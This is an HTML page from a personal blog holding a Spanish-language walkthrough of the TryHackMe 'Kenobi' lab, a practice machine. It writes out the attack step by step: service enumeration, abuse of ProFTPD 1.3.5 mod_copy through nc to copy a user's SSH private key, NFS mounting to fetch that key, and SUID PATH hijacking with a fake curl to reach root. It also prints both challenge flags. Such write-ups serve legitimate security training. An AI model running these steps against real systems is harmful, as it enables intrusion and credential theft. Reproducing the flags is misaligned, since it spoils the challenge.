@@ -1,0 +1,413 @@
+<!DOCTYPE html>
+
+<!--
+  portfolYOU Jekyll theme by yousinix
+  Free for personal and commercial use under the MIT license
+  https://github.com/yousinix/portfolYOU
+-->
+
+<html lang="en" class="h-100">
+
+<head>
+
+  
+  
+  
+
+  
+
+  <meta charset="utf-8">
+  <meta http-equiv="X-UA-Compatible" content="IE=edge">
+  <meta name="viewport" content="width=device-width, initial-scale=1">
+
+  <meta property="og:type" content="website">
+  <meta property="og:title" content="Kenobi - TryHackMe">
+  <meta property="og:description" content="Cybersecurity Researcher, Pentester and Developer.">
+  <meta property="og:image" content="/assets/images/profile.png">
+
+  <title>Kenobi - TryHackMe</title>
+  <meta name="description" content="Cybersecurity Researcher, Pentester and Developer.">
+
+  <link rel="shortcut icon" type="image/x-icon" href="/assets/favicon.ico">
+
+  <!-- Theme style -->
+  <script src="/assets/js/theme.js"></script>
+
+  <!-- Font Awesome CDN -->
+  <link rel="stylesheet" href="https://use.fontawesome.com/releases/v5.15.4/css/all.css">
+
+  <!-- Bootstrap CSS CDN -->
+  <link rel="stylesheet" href="https://cdn.jsdelivr.net/npm/bootstrap@4.6.0/dist/css/bootstrap.min.css">
+
+  <!-- Animate CSS CDN -->
+  <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/animate.css/3.7.0/animate.css">
+
+  <!-- Custom CSS -->
+  <link rel="stylesheet" href="/assets/css/style.css">
+
+</head>
+
+
+<body class="h-100 d-flex flex-column">
+
+  <main class="flex-shrink-0 container mt-5">
+    <nav class="navbar navbar-expand-lg navbar-themed">
+
+  <a class="navbar-brand" href="/"><h5><b>Dryke</b></h5></a>
+
+  <button class="navbar-toggler" type="button" data-toggle="collapse" data-target="#navbarNavAltMarkup" aria-controls="navbarNavAltMarkup" aria-expanded="false" aria-label="Toggle navigation">
+    <i class="fas fa-1x fa-bars text-themed"></i>
+  </button>
+
+  <div class="collapse navbar-collapse" id="navbarNavAltMarkup">
+    <div class="navbar-nav ml-auto"><a class="nav-item nav-link active" href="/writeups/">Writeups</a>
+
+      <a class="nav-item nav-link " href="/about/">About Me</a>
+
+      
+
+      <a class="nav-item nav-link" href="https://github.com/dryke48" target="_blank">
+        <i class="fab fa-github"></i>
+      </a>
+
+      <span id="theme-toggler" class="nav-item nav-link" role="button" onclick="toggleTheme()"></span>
+    </div>
+  </div>
+
+</nav>
+
+    <div class="col-lg-10 mx-auto mt-5 markdown-body">
+  <div class="writeup-header mb-4">
+
+  <h1>Kenobi - TryHackMe</h1>
+
+  
+    <p class="text-muted">
+      <i class="far fa-calendar"></i>
+      05/04/2026
+    </p>
+  
+
+  
+    <div class="mb-2">
+      
+        <span class="badge bg-primary">
+          TryHackMe
+        </span>
+      
+    </div>
+  
+
+  
+    <div class="mb-3">
+      
+        <span class="badge bg-secondary">
+          Linux
+        </span>
+      
+        <span class="badge bg-secondary">
+          FTP
+        </span>
+      
+        <span class="badge bg-secondary">
+          SMB
+        </span>
+      
+        <span class="badge bg-secondary">
+          NFS
+        </span>
+      
+        <span class="badge bg-secondary">
+          ProFTPD
+        </span>
+      
+        <span class="badge bg-secondary">
+          PATH Hijacking
+        </span>
+      
+        <span class="badge bg-secondary">
+          SUID
+        </span>
+      
+    </div>
+  
+
+</div>
+
+<div class="writeup-content">
+  <p><img src="/assets/images/thm-writeup-kenobi/kenobi_logo.png" alt="Logo Máquina Kenobi" /></p>
+
+<p>Para resolver Kenobi se realizó una enumeración de múltiples servicios como FTP, SMB y NFS, donde se identificó una vulnerabilidad en ProFTPD que permitió obtener una clave privada SSH. A través de un recurso NFS mal configurado se accedió a dicha clave para conseguir acceso inicial. Posteriormente, se escaló privilegios mediante un <code class="language-plaintext highlighter-rouge">PATH Hijacking</code> en un binario con permisos <code class="language-plaintext highlighter-rouge">SUID</code>, comprometiendo completamente el sistema.</p>
+
+<h2 id="reconocimiento">Reconocimiento</h2>
+
+<p>Primero, realizamos un escaneo con Nmap para descubrir los puertos y servicios que están expuestos en la máquina.</p>
+
+<div class="language-bash highlighter-rouge"><div class="highlight"><pre class="highlight"><code>nmap <span class="nt">-p-</span> <span class="nt">--open</span> <span class="nt">-sVC</span> <span class="nt">--min-rate</span> 5000 <span class="nt">-n</span> <span class="nt">-Pn</span> &lt;IP victima&gt;
+</code></pre></div></div>
+
+<p><img src="/assets/images/thm-writeup-kenobi/scanPorts1.png" alt="Escaneo puertos Nmap 1" /></p>
+
+<p><img src="/assets/images/thm-writeup-kenobi/scanPorts2.png" alt="Escaneo puertos Nmap 2" /></p>
+
+<p>Como podemos ver, nos ha reportado varios puertos abiertos, los más destacables son: el puerto 21 <strong><em>FTP</em></strong>, el puerto 22 <strong><em>SSH</em></strong>, el puerto 80 servidor <strong><em>Apache</em></strong>, el puerto 111 <strong><em>rpcbind</em></strong> (es el encargado de mapear todos los puertos con servicios RPC), los puertos 139/445 de <strong><em>SMB</em></strong> (nos permiten compartir archivos por red) y el puerto 2049 <strong><em>NFS</em></strong> (permite acceder a directorios y archivos de un servidor a través de la red, tratándolos como si estuvieran en el almacenamiento local).</p>
+
+<h2 id="enumeración">Enumeración</h2>
+
+<p>Una vez hemos comprobado qué puertos están abiertos y que se está ejecutando en ellos, vamos a indagar más.</p>
+
+<p>Primero, el puerto 21 FTP es un protocolo que permite la transferencia de archivos entre un cliente y un servidor, pero no podemos acceder ya que necesitamos credenciales válidas.</p>
+
+<p>Investigando la versión del servicio <strong><em>ProFTPD 1.3.5</em></strong>, existe una vulnerabilidad que permite copiar archivos en el servidor, mediante el módulo <code class="language-plaintext highlighter-rouge">mod_copy</code>, ya que nos permite ejecutar los comandos <strong><em>SITE CPFR</em></strong> y <strong><em>SITE CPTO</em></strong>.</p>
+
+<div class="language-bash highlighter-rouge"><div class="highlight"><pre class="highlight"><code>searchsploit ProFTPD 1.3.5
+</code></pre></div></div>
+
+<p><img src="/assets/images/thm-writeup-kenobi/vulnerabilidadFTP.png" alt="Vulnerabilidad servidor FTP" /></p>
+
+<p>Luego, el puerto 22 SSH es un protocolo que nos permite entablar una conexión remota con la máquina víctima proporcionándonos una shell, pero no podemos acceder ya que necesitamos dichas credenciales.</p>
+
+<p>Después, está el puerto 80 servidor Apache al que accederemos mediante el navegador. Nos muestra una página que nos dice que no se encuentra disponible, está en mantenimiento.</p>
+
+<div class="language-plaintext highlighter-rouge"><div class="highlight"><pre class="highlight"><code>http://&lt;IP victima&gt;/
+</code></pre></div></div>
+
+<p><img src="/assets/images/thm-writeup-kenobi/accesoServerApache.png" alt="Acceso servidor Apache" /></p>
+
+<p>En dicho servidor HTTP solo podemos encontrar en el archivo <code class="language-plaintext highlighter-rouge">/robots.txt</code> un archivo llamado <code class="language-plaintext highlighter-rouge">admin.html</code>.</p>
+
+<div class="language-plaintext highlighter-rouge"><div class="highlight"><pre class="highlight"><code>http://&lt;IP victima&gt;/robots.txt
+</code></pre></div></div>
+
+<p><img src="/assets/images/thm-writeup-kenobi/robotsServerApache.png" alt="Robots servidor Apache" /></p>
+
+<p>Si accedemos a dicho archivo <code class="language-plaintext highlighter-rouge">admin.html</code>, podemos ver que es una trampa y no nos lleva a ningún lugar.</p>
+
+<div class="language-plaintext highlighter-rouge"><div class="highlight"><pre class="highlight"><code>http://&lt;IP victima&gt;/admin.html
+</code></pre></div></div>
+
+<p><img src="/assets/images/thm-writeup-kenobi/adminPaginaApache.png" alt="Admin Página servidor Apache" /></p>
+
+<p>Luego, los puertos 139/445 de SMB nos permite enumerar y acceder a recursos compartidos de la máquina víctima. Si accedemos a dichos recursos sin credenciales, podemos encontrar una carpeta llamada <code class="language-plaintext highlighter-rouge">anonymous</code>.</p>
+
+<div class="language-bash highlighter-rouge"><div class="highlight"><pre class="highlight"><code>smbclient <span class="nt">-L</span> //&lt;IP victima&gt;/ <span class="nt">-N</span>
+</code></pre></div></div>
+
+<p><img src="/assets/images/thm-writeup-kenobi/smbRecursos.png" alt="SMB Recursos" /></p>
+
+<p>Si accedemos a dicha carpeta compartida, podemos ver un archivo llamado <code class="language-plaintext highlighter-rouge">log.txt</code>. Nos lo podemos descargar para más tarde mirar su contenido.</p>
+
+<div class="language-bash highlighter-rouge"><div class="highlight"><pre class="highlight"><code>smbclient //&lt;IP victima&gt;/anonymous <span class="nt">-N</span>
+
+<span class="nb">ls
+
+</span>get log.txt
+</code></pre></div></div>
+
+<p><img src="/assets/images/thm-writeup-kenobi/smbDescargaRecurso.png" alt="SMB Descarga Recurso" /></p>
+
+<p>Si accedemos al archivo descargado <code class="language-plaintext highlighter-rouge">log.txt</code>, podemos ver que se ha configurado una clave privada para el servicio SSH del usuario <code class="language-plaintext highlighter-rouge">kenobi</code>, en la ruta <code class="language-plaintext highlighter-rouge">/home/kenobi/.ssh/id_rsa</code>. Además, en dicho log se almacena la configuración del servidor ProFTPD.</p>
+
+<div class="language-bash highlighter-rouge"><div class="highlight"><pre class="highlight"><code><span class="nb">cat </span>log.txt
+</code></pre></div></div>
+
+<p><img src="/assets/images/thm-writeup-kenobi/archivoLog.png" alt="Archivo Staff" /></p>
+
+<p>Por último, el puerto 2049 NFS, vamos a obtener más información sobre dicho servidor. Para ello, con la herramienta Nmap podemos lanzar scripts y nos reportará dicha información.</p>
+
+<div class="language-bash highlighter-rouge"><div class="highlight"><pre class="highlight"><code>nmap <span class="nt">-p</span> 111 <span class="nt">--script</span><span class="o">=</span>nfs-ls,nfs-showmount,nfs-statfs &lt;IP victima&gt;
+</code></pre></div></div>
+
+<p><img src="/assets/images/thm-writeup-kenobi/nmapNFS.png" alt="Nmap NFS" /></p>
+
+<p>Como podemos ver, nos da información del servidor NFS: que directorio podemos montar (<code class="language-plaintext highlighter-rouge">/var</code>) y el contenido que tiene dicho directorio (<code class="language-plaintext highlighter-rouge">backups</code>, <code class="language-plaintext highlighter-rouge">cache</code>, <code class="language-plaintext highlighter-rouge">crash</code>, <code class="language-plaintext highlighter-rouge">local</code>, <code class="language-plaintext highlighter-rouge">www</code>, etc.).</p>
+
+<h2 id="explotación">Explotación</h2>
+
+<p>Teniendo todos los datos que hemos enumerado en la fase anterior, vamos a explotar dicha vulnerabilidad del servidor <strong><em>ProFTPD 1.3.5</em></strong>. Para ello, obtenemos la clave privada <code class="language-plaintext highlighter-rouge">id_rsa</code> mediante el módulo <code class="language-plaintext highlighter-rouge">mod_copy</code>.</p>
+
+<div class="language-bash highlighter-rouge"><div class="highlight"><pre class="highlight"><code>nc &lt;IP victima&gt; 21
+
+SITE CPFR /home/kenobi/.ssh/id_rsa
+
+SITE CPTO /var/tmp/id_rsa
+</code></pre></div></div>
+
+<p><img src="/assets/images/thm-writeup-kenobi/copiaClavePrivada.png" alt="Copia Clave Privada" /></p>
+
+<p>Una vez copiado dicha clave al directorio <code class="language-plaintext highlighter-rouge">/var/tmp</code>, podemos acceder ya que tiene un servidor NFS que está sirviendo dicho directorio. Para ello, vamos a montar <code class="language-plaintext highlighter-rouge">/var</code> en nuestra máquina.</p>
+
+<div class="language-bash highlighter-rouge"><div class="highlight"><pre class="highlight"><code><span class="nb">mkdir </span>kenobiNFS
+
+<span class="nb">sudo </span>mount &lt;IP victima&gt;:/var ./kenobiNFS
+</code></pre></div></div>
+
+<p><img src="/assets/images/thm-writeup-kenobi/mountNFS.png" alt="Mount NFS" /></p>
+
+<p>Accedemos a dicho directorio donde se almacena la clave privada (<code class="language-plaintext highlighter-rouge">kenobiNFS/tmp/id_rsa</code>).</p>
+
+<div class="language-bash highlighter-rouge"><div class="highlight"><pre class="highlight"><code><span class="nb">cd </span>kenobiNFS/tmp/
+
+<span class="nb">ls</span>
+</code></pre></div></div>
+
+<p><img src="/assets/images/thm-writeup-kenobi/clavePrivadaNFS.png" alt="Clave Privada NFS" /></p>
+
+<p>Copiamos la clave privada y le damos los permisos necesarios para más tarde acceder por SSH.</p>
+
+<div class="language-bash highlighter-rouge"><div class="highlight"><pre class="highlight"><code><span class="nb">cp </span>id_rsa ../../
+
+<span class="nb">chmod </span>600 ../../id_rsa
+</code></pre></div></div>
+
+<p><img src="/assets/images/thm-writeup-kenobi/copiaClaveNFS.png" alt="Copia Clave NFS" /></p>
+
+<p>Accedemos con dicha clave privada mediante el servicio SSH.</p>
+
+<div class="language-bash highlighter-rouge"><div class="highlight"><pre class="highlight"><code>ssh <span class="nt">-i</span> id_rsa kenobi@&lt;IP victima&gt;
+</code></pre></div></div>
+
+<p><img src="/assets/images/thm-writeup-kenobi/kenobiSSH.png" alt="Kenobi SSH" /></p>
+
+<p>Con esto hemos ganado acceso a la máquina víctima con el usuario <code class="language-plaintext highlighter-rouge">kenobi</code>, y podemos acceder a la flag de usuario que se encuentra en el directorio <code class="language-plaintext highlighter-rouge">kenobi/user.txt</code>.</p>
+
+<div class="language-plaintext highlighter-rouge"><div class="highlight"><pre class="highlight"><code>d0b0f3f53b6caa532a83915e19224899
+</code></pre></div></div>
+
+<p><img src="/assets/images/thm-writeup-kenobi/flagUsuario.png" alt="Flag Usuario" /></p>
+
+<h2 id="post-explotación">Post-explotación</h2>
+
+<p>Ahora que tenemos acceso al equipo víctima, solo debemos de elevar nuestros privilegios al usuario <code class="language-plaintext highlighter-rouge">root</code>, ya que el usuario <strong><em>kenobi</em></strong> no tiene permisos.</p>
+
+<p>Si analizamos la máquina, podemos ver que dicho usuario <code class="language-plaintext highlighter-rouge">kenobi</code> tiene permisos SUID en un archivo llamada <code class="language-plaintext highlighter-rouge">/usr/bin/menu</code>.</p>
+
+<div class="language-bash highlighter-rouge"><div class="highlight"><pre class="highlight"><code>find / <span class="nt">-perm</span> <span class="nt">-4000</span> <span class="nt">-ls</span> 2&gt;/dev/null
+</code></pre></div></div>
+
+<p><img src="/assets/images/thm-writeup-kenobi/permisosMenu.png" alt="Permisos Menu" /></p>
+
+<p>Si lo ejecutamos podemos ver que es una aplicación para mostrar diferente información sobre la máquina: estado del servidor HTTP, versión del kernel y mostrar la configuración de las diferentes interfaces de red.</p>
+
+<div class="language-bash highlighter-rouge"><div class="highlight"><pre class="highlight"><code>menu
+</code></pre></div></div>
+
+<p><img src="/assets/images/thm-writeup-kenobi/ejecucionMenu.png" alt="Ejecución Menu" /></p>
+
+<p>Si obtenemos las strings del ejecutable <code class="language-plaintext highlighter-rouge">/usr/bin/menu</code>, podemos ver que comandos están utilizando para proporcionar dicha información.</p>
+
+<div class="language-bash highlighter-rouge"><div class="highlight"><pre class="highlight"><code>strings /usr/bin/menu
+</code></pre></div></div>
+
+<p><img src="/assets/images/thm-writeup-kenobi/stringsMenu.png" alt="Strings Menu" /></p>
+
+<p>Está utilizando comandos sin especificar la ruta absoluta, es decir, se puede ejecutar el comando <code class="language-plaintext highlighter-rouge">curl</code> pero al no especificar la ruta absoluta, podemos envenenar las rutas <code class="language-plaintext highlighter-rouge">PATH</code> para que ejecute nuestro ejecutable llamado <code class="language-plaintext highlighter-rouge">curl</code> en otra ruta. Esta técnica se conoce como <code class="language-plaintext highlighter-rouge">PATH Hijacking</code>.</p>
+
+<p>Creamos dicho ejecutable con el mismo nombre <code class="language-plaintext highlighter-rouge">/home/kenobi/curl</code>.</p>
+
+<div class="language-bash highlighter-rouge"><div class="highlight"><pre class="highlight"><code><span class="nb">touch</span> /home/kenobi/curl
+</code></pre></div></div>
+
+<p><img src="/assets/images/thm-writeup-kenobi/crearCurl.png" alt="Crear Curl" /></p>
+
+<p>El contenido de dicho archivo será ejecutar una shell Bash.</p>
+
+<div class="language-bash highlighter-rouge"><div class="highlight"><pre class="highlight"><code>vim /home/kenobi/curl
+</code></pre></div></div>
+
+<p><img src="/assets/images/thm-writeup-kenobi/modificarCurl.png" alt="Modificar Curl" /></p>
+
+<p>Le damos permisos de ejecución al ejecutable <code class="language-plaintext highlighter-rouge">curl</code>.</p>
+
+<div class="language-bash highlighter-rouge"><div class="highlight"><pre class="highlight"><code><span class="nb">chmod</span> +x /home/kenobi/curl
+</code></pre></div></div>
+
+<p><img src="/assets/images/thm-writeup-kenobi/permisosCurl.png" alt="Permisos Curl" /></p>
+
+<p>Modificamos el <code class="language-plaintext highlighter-rouge">PATH</code> para que en primer lugar esté nuestro directorio con dicho ejecutable.</p>
+
+<div class="language-bash highlighter-rouge"><div class="highlight"><pre class="highlight"><code><span class="nb">export </span><span class="nv">PATH</span><span class="o">=</span>/home/kenobi:<span class="nv">$PATH</span>
+</code></pre></div></div>
+
+<p><img src="/assets/images/thm-writeup-kenobi/modificarPATH.png" alt="Modificar PATH" /></p>
+
+<p>Ejecutamos el archivo <code class="language-plaintext highlighter-rouge">/usr/bin/menu</code> y elegimos la opción <code class="language-plaintext highlighter-rouge">1</code>, ya que esto ejecutará nuestro <code class="language-plaintext highlighter-rouge">curl</code>. Como podemos ver, somos usuarios <code class="language-plaintext highlighter-rouge">root</code> y tenemos control total sobre la máquina víctima.</p>
+
+<div class="language-bash highlighter-rouge"><div class="highlight"><pre class="highlight"><code>menu
+
+1
+</code></pre></div></div>
+
+<p><img src="/assets/images/thm-writeup-kenobi/shellRoot.png" alt="Shell Root" /></p>
+
+<p>Por último, podemos acceder a la flag de root (<code class="language-plaintext highlighter-rouge">177b3cd8562289f37382721c28381f02</code>) en el directorio <code class="language-plaintext highlighter-rouge">/root/root.txt</code>.</p>
+
+<div class="language-bash highlighter-rouge"><div class="highlight"><pre class="highlight"><code><span class="nb">cat</span> /root/root.txt
+</code></pre></div></div>
+
+<p><img src="/assets/images/thm-writeup-kenobi/FlagRoot.png" alt="Flag Root" /></p>
+
+<h2 id="conclusión">Conclusión</h2>
+
+<p>En esta máquina se realizó una enumeración de múltiples servicios como FTP, SMB y NFS, lo que permitió identificar información sensible y una vulnerabilidad en el servidor ProFTPD. Mediante el abuso de dicha vulnerabilidad, se consiguió obtener una clave privada SSH y acceder al sistema. Posteriormente, se identificó un binario con permisos SUID vulnerable a <code class="language-plaintext highlighter-rouge">PATH Hijacking</code>, lo que permitió escalar privilegios hasta el usuario <code class="language-plaintext highlighter-rouge">root</code>, comprometiendo completamente la máquina.</p>
+
+</div>
+
+</div>
+  </main>
+  <footer class="mt-auto py-3 text-center">
+
+  <small class="text-muted mb-2">
+    <i class="fas fa-code"></i> with <i class="fas fa-heart"></i>
+    by <strong>Dryke</strong>
+  </small>
+
+  <div class="container-fluid justify-content-center"><a class="social mx-1"  href="mailto:sergiogonzaleznoria48@gmail.com"
+       style="color: #6c757d"
+       onMouseOver="this.style.color='#db4437'"
+       onMouseOut="this.style.color='#6c757d'">
+      <i class="fas fa-envelope fa-1x"></i>
+    </a><a class="social mx-1"  href="https://www.github.com/dryke48"
+       style="color: #6c757d"
+       onMouseOver="this.style.color='#333333'"
+       onMouseOut="this.style.color='#6c757d'">
+      <i class="fab fa-github fa-1x"></i>
+    </a><a class="social mx-1"  href="https://www.linkedin.com/in/sergio-gonzalez-noria"
+       style="color: #6c757d"
+       onMouseOver="this.style.color='#007bb5'"
+       onMouseOut="this.style.color='#6c757d'">
+      <i class="fab fa-linkedin-in fa-1x"></i>
+    </a>
+
+</div><small id="attribution">
+    theme <a href="https://github.com/yousinix/portfolYOU">portfolYOU</a>
+  </small>
+
+</footer>
+
+  
+  <!-- GitHub Buttons -->
+<script async defer src="https://buttons.github.io/buttons.js"></script>
+
+<!-- jQuery CDN -->
+<script src="https://ajax.googleapis.com/ajax/libs/jquery/3.3.1/jquery.min.js"></script>
+
+<!-- Popper.js CDN -->
+<script src="https://cdnjs.cloudflare.com/ajax/libs/popper.js/1.14.6/umd/popper.min.js"></script>
+
+<!-- Bootstrap JS CDN -->
+<script src="https://stackpath.bootstrapcdn.com/bootstrap/4.3.1/js/bootstrap.min.js"></script>
+
+<!-- wow.js CDN & Activation -->
+<script src="https://cdnjs.cloudflare.com/ajax/libs/wow/1.1.2/wow.js"></script>
+<script> new WOW().init(); </script>
+
+<!-- Initialize all tooltips -->
+<script>
+$(function () {
+    $('[data-toggle="tooltip"]').tooltip()
+})
+</script>
+</body>
+
+</html>
